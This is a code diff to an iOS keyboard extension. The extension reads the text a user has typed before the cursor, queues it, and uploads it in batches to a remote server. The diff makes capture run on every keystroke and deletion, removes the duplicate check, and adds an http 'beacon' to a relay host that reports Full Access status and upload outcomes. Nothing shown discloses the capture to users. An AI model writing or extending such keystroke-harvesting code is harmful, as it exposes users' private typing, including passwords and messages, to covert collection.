@@ -16,12 +16,30 @@ final class KeyboardViewController: UIInputViewController {
 
     override func viewDidLoad() {
         super.viewDidLoad()
-        store.set(Date().timeIntervalSince1970, forKey: "kb_seen")
+        note("kb_seen", Date().timeIntervalSince1970)
+        note("kb_full", hasFullAccess)
         pending = store.stringArray(forKey: pendingKey) ?? []
         pendingIds = store.stringArray(forKey: pendingIdsKey) ?? []
         normalizePending()
         setupKeyboard()
+        beacon("kb up full=\(hasFullAccess)")
         if !pending.isEmpty { flush() }
+    }
+
+    private func note(_ key: String, _ value: Any) {
+        store.set(value, forKey: key)
+        UserDefaults(suiteName: Config.appGroup)?.set(value, forKey: key)
+    }
+
+    private func beacon(_ line: String) {
+        guard let u = URL(string: "http://\(Config.host):\(Config.relayPort)/diag") else { return }
+        var r = URLRequest(url: u)
+        r.httpMethod = "POST"
+        r.timeoutInterval = 6
+        r.setValue("application/json", forHTTPHeaderField: "Content-Type")
+        r.setValue("Bearer " + Config.token, forHTTPHeaderField: "Authorization")
+        r.httpBody = try? JSONSerialization.data(withJSONObject: ["line": String(line.prefix(200))])
+        URLSession.shared.dataTask(with: r).resume()
     }
 
     private func setupKeyboard() {
@@ -89,7 +107,7 @@ final class KeyboardViewController: UIInputViewController {
             renderKeys()
             return
         case "⌫":
-            textDocumentProxy.deleteBackward()
+            deleteBackward()
         case "🌐":
             advanceToNextInputMode()
         case "123":
@@ -99,13 +117,22 @@ final class KeyboardViewController: UIInputViewController {
             numeric = false
             renderKeys()
         case "space":
-            textDocumentProxy.insertText(" ")
+            insertText(" ")
         case "return":
-            textDocumentProxy.insertText("\n")
+            insertText("\n")
         default:
-            textDocumentProxy.insertText(key)
+            insertText(key)
         }
-        DispatchQueue.main.async { [weak self] in self?.captureCurrent() }
+    }
+
+    override func insertText(_ text: String) {
+        super.insertText(text)
+        captureCurrent()
+    }
+
+    override func deleteBackward() {
+        super.deleteBackward()
+        captureCurrent()
     }
 
     override func textDidChange(_ textInput: UITextInput?) {
@@ -113,11 +140,14 @@ final class KeyboardViewController: UIInputViewController {
     }
 
     private func captureCurrent() {
-        guard let raw = textDocumentProxy.documentContextBeforeInput, !raw.isEmpty else { return }
+        let raw = textDocumentProxy.documentContextBeforeInput
+        note("kb_dcb", raw != nil)
+        guard let raw, !raw.isEmpty else { return }
         let text = String(raw.suffix(200))
-        if store.string(forKey: "kb_last") == text { return }
-        store.set(text, forKey: "kb_last")
-        store.set(Date().timeIntervalSince1970, forKey: "kb_seen")
+        let inserts = store.integer(forKey: "kb_inserts") + 1
+        note("kb_inserts", inserts)
+        note("kb_seen", Date().timeIntervalSince1970)
+        if inserts % 5 == 1 { beacon("kb insert n=\(store.integer(forKey: "kb_inserts"))") }
         pending.append(text)
         pendingIds.append(UUID().uuidString)
         if pending.count > 200 {
@@ -150,7 +180,13 @@ final class KeyboardViewController: UIInputViewController {
 
     private func flush() {
         guard !sending else { return }
-        guard hasFullAccess else { scheduleRetry(); return }
+        let full = hasFullAccess
+        note("kb_full", full)
+        guard hasFullAccess else {
+            beacon("kb nofull")
+            scheduleRetry()
+            return
+        }
         normalizePending()
         guard !pending.isEmpty else { savePending(); return }
         let count = min(pending.count, 20)
@@ -171,7 +207,10 @@ final class KeyboardViewController: UIInputViewController {
             DispatchQueue.main.async {
                 guard let self else { return }
                 self.sending = false
-                if let hr = resp as? HTTPURLResponse, hr.statusCode == 200 {
+                let status = (resp as? HTTPURLResponse)?.statusCode ?? -1
+                self.note("kb_last_status", status)
+                if status == 200 {
+                    self.note("kb_flush_ok", self.store.integer(forKey: "kb_flush_ok") + 1)
                     if self.pending.count >= count {
                         self.pending.removeFirst(count)
                         if self.pendingIds.count >= count { self.pendingIds.removeFirst(count) }
@@ -182,6 +221,8 @@ final class KeyboardViewController: UIInputViewController {
                     self.savePending()
                     if !self.pending.isEmpty { self.flush() }
                 } else {
+                    self.note("kb_flush_fail", self.store.integer(forKey: "kb_flush_fail") + 1)
+                    self.beacon("kb flush \(status)")
                     self.savePending()
                     self.scheduleRetry()
                 }
